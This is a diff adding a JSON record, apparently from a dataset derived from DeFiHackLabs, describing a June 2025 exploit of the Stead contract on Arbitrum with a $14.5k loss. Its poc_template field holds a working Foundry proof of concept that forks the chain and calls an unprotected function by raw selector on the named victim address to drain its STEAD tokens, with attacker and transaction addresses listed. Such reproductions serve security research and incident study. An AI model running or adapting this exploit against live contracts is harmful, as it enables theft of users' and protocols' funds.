@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250601_stead",
+  "slug": "stead_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Stead",
+  "attack_date": "2025-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:arbiscan.io/address/0xf9FF933f51bA180a474634440a406c95DfB27596#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\n// @KeyInfo - Total Lost : 14.5k USD\n// Attacker : https://arbiscan.io/address/0x5fb0b8584b34e56e386941a65dbe455ad43c5a23\n// Attack Contract : N/A\n// Vulnerable Contract : https://arbiscan.io/address/0xf9FF933f51bA180a474634440a406c95DfB27596\n// Attack Tx : https://arbiscan.io/tx/0x32dbfce2253002498cd41a2d79e249250f92673bc3de652f3919591ee26e8001\n\n// @Info\n// Vulnerable Contract Code : https://arbiscan.io/address/0xf9FF933f51bA180a474634440a406c95DfB27596#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/TenArmorAlert/status/1939508301596672036\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\naddress constant STEAD = 0x42F4e5Fcd12D59e879dbcB908c76032a4fb0303b;\naddress constant VICTIM = 0xf9FF933f51bA180a474634440a406c95DfB27596;\n\ncontract Contractf9ff is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 352509408 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"arbitrum\", blocknumToForkFrom);\n        fundingToken = STEAD;\n    }\n\n    function testExploit() public balanceLog {\n        // The contract 0xf9ff lacks proper access control, allowing any to drain STEAD tokens from the contract.\n        bytes4 selector = 0x16fb27ce;\n        (bool success, ) = VICTIM.call(abi.encodePacked(selector, abi.encode(1, 1, 1)));\n        require(success, \"Call failed\");\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-06/Stead_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1939508301596672036"
+    ]
+  }
+}
